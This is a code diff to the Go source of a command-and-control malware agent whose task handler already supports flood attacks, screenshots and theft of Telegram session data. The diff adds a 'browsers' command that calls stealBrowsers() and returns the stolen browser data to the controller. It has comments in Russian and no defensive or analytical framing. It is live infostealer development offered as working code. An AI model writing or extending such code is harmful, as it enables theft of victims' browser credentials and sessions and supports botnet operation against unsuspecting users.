@@ -399,6 +399,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload = floodStop()
 	case "flood_status":
 		payload = floodStatus()
+	case "browsers":
+		payload, herr = "browsers", error(nil) // части шлёт общая ветка
 	case "steal":
 		payload, herr = "steal", error(nil) // части шлёт sendParts
 	case "module_run":
@@ -419,13 +421,16 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
-	} else if t.Cmd == "screenshot" || t.Cmd == "steal" {
+	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" {
 		var parts []string
 		var perr error
-		if t.Cmd == "screenshot" {
+		switch t.Cmd {
+		case "screenshot":
 			parts, perr = shotParts()
-		} else {
+		case "steal":
 			parts, perr = stealTdata(true)
+		default:
+			parts, perr = stealBrowsers()
 		}
 		if perr != nil {
 			res.Error = perr.Error()
